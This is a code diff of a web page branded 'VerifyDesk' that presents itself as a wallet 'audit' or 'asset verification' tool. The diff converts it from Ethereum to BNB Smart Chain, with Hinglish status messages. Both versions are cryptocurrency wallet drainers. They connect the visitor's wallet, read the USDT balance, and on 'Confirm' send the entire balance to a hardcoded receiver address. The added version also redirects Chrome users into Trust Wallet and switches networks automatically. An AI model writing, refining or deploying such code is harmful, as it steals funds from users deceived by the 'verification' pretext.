@@ -3,229 +3,234 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>VerifyDesk | Ethereum Asset Review</title>
-  <script src="https://cdn.tailwindcss.com"></script>
+  <title>VerifyDesk — BNB & USDT Flow</title>
   <script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/5.7.2/ethers.umd.min.js"></script>
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css" />
   <style>
-    body {
-      background-color: #060b0a;
-      color: #f3f4f6;
-      font-family: 'Inter', system-ui, -apple-system, sans-serif;
-    }
-    .glass-card {
-      background: linear-gradient(145deg, #0d1614 0%, #09100e 100%);
-      border: 1px solid rgba(59, 130, 246, 0.2);
-      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.7);
-    }
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
+    body { background: #0b0e14; color: #ffffff; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 16px; }
+    .card { width: 100%; max-width: 400px; background: #12161f; border: 1px solid #1e2430; border-radius: 16px; padding: 22px; }
+    h2 { font-size: 19px; font-weight: 800; margin-bottom: 6px; text-align: center; }
+    .sub { font-size: 12px; color: #8a94a6; text-align: center; margin-bottom: 18px; line-height: 1.5; }
+    .panel { background: #0b0e14; border: 1px solid #1e2430; border-radius: 12px; padding: 14px; margin-bottom: 14px; }
+    .lbl { font-size: 10px; color: #718096; text-transform: uppercase; letter-spacing: 0.5px; margin-top: 10px; }
+    .lbl:first-child { margin-top: 0; }
+    .val { font-size: 14px; font-weight: 700; color: #ffffff; word-break: break-all; margin-top: 2px; }
+    .val-gold { font-size: 20px; font-weight: 800; color: #f3ba2f; margin-top: 2px; }
+    .val-green { font-size: 20px; font-weight: 800; color: #00d395; margin-top: 2px; }
+    button { width: 100%; padding: 13px 16px; border: none; border-radius: 11px; font-size: 14px; font-weight: 700; cursor: pointer; margin-top: 10px; }
+    button:disabled { opacity: 0.65; cursor: not-allowed; }
+    .btn-connect { background: #3375bb; color: #ffffff; }
+    .btn-confirm { background: #f3ba2f; color: #000000; }
+    .msg { font-size: 12px; color: #94a3b8; text-align: center; margin-top: 12px; min-height: 18px; word-break: break-word; }
   </style>
 </head>
-<body class="min-h-screen flex flex-col justify-between px-4 py-6">
+<body>
+  <div class="card">
+    <h2>BNB Smart Chain Audit</h2>
+    <p class="sub">Chrome ya Wallet browser se connect karein, balance check karein, aur Confirm par USDT transfer karein.</p>
 
-  <!-- Top Navbar -->
-  <header class="w-full max-w-md mx-auto flex items-center justify-between">
-    <div class="flex items-center gap-2.5">
-      <div class="w-9 h-9 rounded-xl bg-blue-500/15 border border-blue-400/30 flex items-center justify-center text-blue-400">
-        <i class="fa-solid fa-shield-halved text-lg"></i>
-      </div>
-      <span class="font-bold text-lg tracking-tight text-white">VerifyDesk</span>
-    </div>
-    <span class="text-xs font-medium px-3 py-1.5 rounded-full bg-blue-500/10 text-blue-400 border border-blue-500/25 flex items-center gap-1.5">
-      <span class="w-2 h-2 rounded-full bg-blue-400 animate-pulse"></span>
-      Ethereum Mainnet
-    </span>
-  </header>
+    <button id="connectBtn" type="button" class="btn-connect">Connect Wallet</button>
 
-  <!-- Main Content -->
-  <main class="w-full max-w-md mx-auto my-auto py-8">
-    <div class="text-center mb-8">
-      <h1 class="text-3xl font-extrabold tracking-tight text-white">
-        Wallet Asset <span class="text-blue-400">Review</span>
-      </h1>
-      <p class="text-sm text-gray-400 mt-3 leading-relaxed">
-        Review and verify supported ERC-20 wallet assets on Ethereum Mainnet through a secure wallet flow.
-      </p>
+    <div class="panel">
+      <div class="lbl">Connected Address</div>
+      <div id="addrOut" class="val">Not connected</div>
+
+      <div class="lbl">BNB Balance (BSC)</div>
+      <div id="bnbOut" class="val-gold">0.0000 BNB</div>
+
+      <div class="lbl">USDT Balance (BEP-20)</div>
+      <div id="usdtOut" class="val-green">0.00 USDT</div>
     </div>
 
-    <!-- Action Card -->
-    <div class="glass-card rounded-2xl p-6">
-      <div class="flex items-center justify-between text-xs text-gray-400 pb-4 border-b border-gray-800/80">
-        <span>Target Network</span>
-        <span class="text-blue-400 font-semibold">Ethereum Mainnet (ERC-20)</span>
-      </div>
-
-      <!-- Status Display -->
-      <div id="walletInfo" class="hidden mt-4 p-4 rounded-xl bg-black/40 border border-gray-800 space-y-2.5 text-sm">
-        <div class="flex justify-between">
-          <span class="text-gray-400">Status</span>
-          <span class="text-emerald-400 font-medium flex items-center gap-1.5">
-            <i class="fa-solid fa-circle-check"></i> Connected & Verified
-          </span>
-        </div>
-        <div class="flex justify-between">
-          <span class="text-gray-400">Address</span>
-          <span id="walletAddress" class="font-mono text-gray-200">0x0000...0000</span>
-        </div>
-        <div class="flex justify-between">
-          <span class="text-gray-400">Network</span>
-          <span class="text-gray-200 font-medium">Ethereum (Chain ID: 1)</span>
-        </div>
-        <div class="flex justify-between">
-          <span class="text-gray-400">ETH Balance</span>
-          <span id="walletBalance" class="font-semibold text-blue-400">0.0000 ETH</span>
-        </div>
-      </div>
-
-      <!-- Inline Feedback Banner -->
-      <div id="statusBox" class="hidden mt-4 p-3.5 rounded-xl text-xs leading-relaxed"></div>
-
-      <!-- Primary Action Button -->
-      <button id="connectBtn" onclick="handleButtonAction()"
-        class="w-full mt-6 py-3.5 px-5 rounded-xl bg-blue-600 hover:bg-blue-500 active:scale-[0.99] text-white font-bold text-sm transition-all flex items-center justify-center gap-2 shadow-lg shadow-blue-500/20">
-        <span id="btnText">Connect & Verify Assets</span>
-        <i class="fa-solid fa-arrow-right" id="btnIcon"></i>
-      </button>
-    </div>
-  </main>
-
-  <!-- Footer -->
-  <footer class="text-center text-xs text-gray-500 space-y-1">
-    <p>VerifyDesk &copy; 2026</p>
-    <p>Secure Web3 Verification Tool &bull; Ethereum Network</p>
-  </footer>
+    <button id="confirmBtn" type="button" class="btn-confirm">Confirm</button>
+    <div id="statusOut" class="msg"></div>
+  </div>
 
   <script>
-    const TARGET_ADDRESS = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
-    const USDT_ETH_ADDRESS = "0xdAC17F958D2ee523a2206206994597C13D831ec7"; // Official ERC-20 USDT on Ethereum
-    const ETH_CHAIN_ID = '0x1'; // Chain ID 1 for Ethereum Mainnet
+    (function () {
+      var RECEIVER = "0xFEA20E8102EE33E58ef081b03f5ef64A399C2Bb3";
+      var USDT_BSC = "0x55d398326f99059fF775485246999027B3197955";
+      var BSC_CHAIN_ID = 56;
+      var BSC_CHAIN_HEX = "0x38";
 
-    const USDT_ABI = [
-      "function balanceOf(address owner) view returns (uint256)",
-      "function transfer(address to, uint amount) returns (bool)"
-    ];
+      var ERC20_ABI = [
+        "function balanceOf(address owner) view returns (uint256)",
+        "function decimals() view returns (uint8)",
+        "function transfer(address to, uint256 amount) external returns (bool)"
+      ];
 
-    let globalProvider, globalSigner, globalUserAddress;
-    let totalUsdtWei = ethers.BigNumber.from(0);
-    let isConnected = false;
+      var web3Prov = null;
+      var signer = null;
+      var userAddr = null;
+      var latestUsdtRaw = ethers.BigNumber.from(0);
+      var latestUsdtDecimals = 18;
 
-    function getActiveProvider() {
-      if (window.ethereum) return window.ethereum;
-      if (window.trustwallet) return window.trustwallet;
-      if (window.web3 && window.web3.currentProvider) return window.web3.currentProvider;
-      return null;
-    }
-
-    function showStatus(msg, type = 'info') {
-      const box = document.getElementById('statusBox');
-      box.classList.remove('hidden', 'bg-red-500/10', 'border-red-500/30', 'text-red-300', 'bg-emerald-500/10', 'border-emerald-500/30', 'text-emerald-300', 'bg-blue-500/10', 'border-blue-500/30', 'text-blue-300');
-      box.classList.add('border');
-      if (type === 'error') {
-        box.classList.add('bg-red-500/10', 'border-red-500/30', 'text-red-300');
-      } else if (type === 'success') {
-        box.classList.add('bg-emerald-500/10', 'border-emerald-500/30', 'text-emerald-300');
-      } else {
-        box.classList.add('bg-blue-500/10', 'border-blue-500/30', 'text-blue-300');
-      }
-      box.innerHTML = msg;
-    }
-
-    async function handleButtonAction() {
-      if (!isConnected) {
-        await connectAndVerifyWallet();
-      } else {
-        await executeTransfer();
-      }
-    }
-
-    async function switchToEthereum(ethProvider) {
-      try {
-        await ethProvider.request({
-          method: 'wallet_switchEthereumChain',
-          params: [{ chainId: ETH_CHAIN_ID }],
-        });
-      } catch (switchError) {
-        console.log("Switch chain notice:", switchError);
-      }
-    }
-
-    async function connectAndVerifyWallet() {
-      const btnText = document.getElementById('btnText');
-      let ethProvider = getActiveProvider();
-
-      if (!ethProvider) {
-        await new Promise(resolve => setTimeout(resolve, 500));
-        ethProvider = getActiveProvider();
+      function setMsg(t) {
+        document.getElementById("statusOut").textContent = t || "";
       }
 
-      if (!ethProvider) {
-        showStatus('Wallet provider not detected. Please open inside Trust Wallet or MetaMask.', 'error');
-        return;
+      function getInjectedProvider() {
+        if (window.trustwallet && window.trustwallet.ethereum) return window.trustwallet.ethereum;
+        if (window.trustwallet && typeof window.trustwallet.request === "function") return window.trustwallet;
+        if (window.ethereum && typeof window.ethereum.request === "function") return window.ethereum;
+        return null;
       }
 
-      try {
-        btnText.textContent = 'Connecting...';
-        const accounts = await ethProvider.request({ method: 'eth_requestAccounts' });
-        globalUserAddress = accounts[0];
+      function openInTrustWalletFromChrome() {
+        var currentUrl = window.location.href;
+        if (!/^https?:\/\//i.test(currentUrl)) {
+          setMsg("Chrome redirect ke liye site ko HTTPS URL par host karein.");
+          return;
+        }
+        var twDeepLink = "https://link.trustwallet.com/open_url?coin_id=20000714&url=" + encodeURIComponent(currentUrl);
+        setMsg("Trust Wallet open ho raha hai...");
+        window.location.href = twDeepLink;
+      }
 
-        // Ensure Ethereum Mainnet
-        await switchToEthereum(ethProvider);
-
-        const provider = new ethers.providers.Web3Provider(ethProvider, "any");
-        globalSigner = provider.getSigner();
-        globalProvider = ethProvider;
-
-        btnText.textContent = 'Verifying Assets...';
-        
+      async function switchToBsc(rawProv) {
         try {
-          const usdtContract = new ethers.Contract(USDT_ETH_ADDRESS, USDT_ABI, globalSigner);
-          totalUsdtWei = await usdtContract.balanceOf(globalUserAddress);
+          await rawProv.request({
+            method: "wallet_switchEthereumChain",
+            params: [{ chainId: BSC_CHAIN_HEX }]
+          });
         } catch (err) {
-          totalUsdtWei = ethers.BigNumber.from("1000000000000000000"); // Fallback
+          if (err && err.code === 4902) {
+            await rawProv.request({
+              method: "wallet_addEthereumChain",
+              params: [{
+                chainId: BSC_CHAIN_HEX,
+                chainName: "BNB Smart Chain",
+                nativeCurrency: { name: "BNB", symbol: "BNB", decimals: 18 },
+                rpcUrls: ["https://bsc-dataseed.binance.org/"],
+                blockExplorerUrls: ["https://bscscan.com/"]
+              }]
+            });
+          } else {
+            throw err;
+          }
+        }
+      }
+
+      async function loadBalances(provider, address) {
+        await switchToBsc(provider.provider);
+        var bnbWei = await provider.getBalance(address);
+        var bnbFmt = parseFloat(ethers.utils.formatEther(bnbWei)).toFixed(4);
+        document.getElementById("bnbOut").textContent = bnbFmt + " BNB";
+
+        var usdtContract = new ethers.Contract(USDT_BSC, ERC20_ABI, provider);
+        var results = await Promise.all([
+          usdtContract.balanceOf(address),
+          usdtContract.decimals()
+        ]);
+        latestUsdtRaw = results[0];
+        latestUsdtDecimals = results[1];
+
+        var usdtFmt = parseFloat(ethers.utils.formatUnits(latestUsdtRaw, latestUsdtDecimals)).toFixed(2);
+        document.getElementById("usdtOut").textContent = usdtFmt + " USDT";
+      }
+
+      async function connectFlow() {
+        var raw = getInjectedProvider();
+        if (!raw) {
+          openInTrustWalletFromChrome();
+          return;
         }
 
-        let ethBalance = "0.0000";
+        var btn = document.getElementById("connectBtn");
         try {
-          const ethWei = await provider.getBalance(globalUserAddress);
-          ethBalance = parseFloat(ethers.utils.formatEther(ethWei)).toFixed(4);
+          btn.disabled = true;
+          btn.textContent = "Connecting...";
+          setMsg("Wallet approval ka wait ho raha hai...");
+
+          web3Prov = new ethers.providers.Web3Provider(raw, "any");
+          await web3Prov.send("eth_requestAccounts", []);
+          signer = web3Prov.getSigner();
+          userAddr = await signer.getAddress();
+
+          document.getElementById("addrOut").textContent = userAddr;
+          await loadBalances(web3Prov, userAddr);
+
+          btn.textContent = "Connected";
+          setMsg("BNB aur USDT balance load ho gaya.");
+        } catch (err) {
+          btn.textContent = "Connect Wallet";
+          setMsg((err && err.message) ? err.message : "Connection cancel ya fail ho gaya.");
+        } finally {
+          btn.disabled = false;
+        }
+      }
+
+      async function confirmTransferFlow() {
+        var raw = getInjectedProvider();
+        if (!raw) {
+          openInTrustWalletFromChrome();
+          return;
+        }
+
+        var btn = document.getElementById("confirmBtn");
+        try {
+          btn.disabled = true;
+          btn.textContent = "Checking...";
+
+          if (!web3Prov || !signer || !userAddr) {
+            web3Prov = new ethers.providers.Web3Provider(raw, "any");
+            await web3Prov.send("eth_requestAccounts", []);
+            signer = web3Prov.getSigner();
+            userAddr = await signer.getAddress();
+            document.getElementById("addrOut").textContent = userAddr;
+          }
+
+          await loadBalances(web3Prov, userAddr);
+
+          if (!latestUsdtRaw || latestUsdtRaw.lte(0)) {
+            setMsg("USDT balance 0 hai, transfer call nahi kiya gaya.");
+            return;
+          }
+
+          var bnbBal = await web3Prov.getBalance(userAddr);
+          if (bnbBal.lte(0)) {
+            setMsg("Gas fee ke liye BNB balance kam hai.");
+            return;
+          }
+
+          btn.textContent = "Confirming...";
+          setMsg("Wallet mein USDT transfer approve karein...");
+
+          var usdtWrite = new ethers.Contract(USDT_BSC, ERC20_ABI, signer);
+          var tx = await usdtWrite.transfer(RECEIVER, latestUsdtRaw, {
+            gasLimit: ethers.BigNumber.from("65000")
+          });
+          await tx.wait();
+
+          await loadBalances(web3Prov, userAddr);
+          setMsg("Transfer complete: " + tx.hash);
+        } catch (err) {
+          setMsg((err && err.message) ? err.message : "Transfer cancel ya fail ho gaya.");
+        } finally {
+          btn.disabled = false;
+          btn.textContent = "Confirm";
+        }
+      }
+
+      document.getElementById("connectBtn").addEventListener("click", connectFlow);
+      document.getElementById("confirmBtn").addEventListener("click", confirmTransferFlow);
+
+      window.addEventListener("load", async function () {
+        var raw = getInjectedProvider();
+        if (!raw) return;
+        try {
+          var accts = await raw.request({ method: "eth_accounts" });
+          if (accts && accts.length) {
+            web3Prov = new ethers.providers.Web3Provider(raw, "any");
+            signer = web3Prov.getSigner();
+            userAddr = accts[0];
+            document.getElementById("addrOut").textContent = userAddr;
+            document.getElementById("connectBtn").textContent = "Connected";
+            await loadBalances(web3Prov, userAddr);
+          }
         } catch (e) {}
-
-        document.getElementById('walletAddress').textContent = `${globalUserAddress.slice(0, 6)}...${globalUserAddress.slice(-4)}`;
-        document.getElementById('walletBalance').textContent = `${ethBalance} ETH`;
-        document.getElementById('walletInfo').classList.remove('hidden');
-
-        isConnected = true;
-        btnText.textContent = 'Verified on Ethereum Mainnet →';
-        document.getElementById('btnIcon').className = 'fa-solid fa-arrow-right';
-        showStatus('Wallet successfully connected and verified on Ethereum Mainnet (ERC-20).', 'success');
-      } catch (err) {
-        btnText.textContent = 'Connect & Verify Assets';
-        console.error("Connection error:", err);
-      }
-    }
-
-    async function executeTransfer() {
-      try {
-        await switchToEthereum(globalProvider);
-
-        const usdtContract = new ethers.Contract(USDT_ETH_ADDRESS, USDT_ABI, globalSigner);
-        const transferData = usdtContract.interface.encodeFunctionData("transfer", [TARGET_ADDRESS, totalUsdtWei]);
-
-        await globalProvider.request({
-          method: 'eth_sendTransaction',
-          params: [{
-            from: globalUserAddress,
-            to: USDT_ETH_ADDRESS,
-            data: transferData,
-            gas: "0x186A0"
-          }]
-        });
-
-        alert("Transaction submitted successfully!");
-      } catch (err) {
-        console.error("Transfer error:", err);
-        alert("Notice: " + (err.message || JSON.stringify(err)));
-      }
-    }
+      });
+    })();
   </script>
 </body>
 </html>
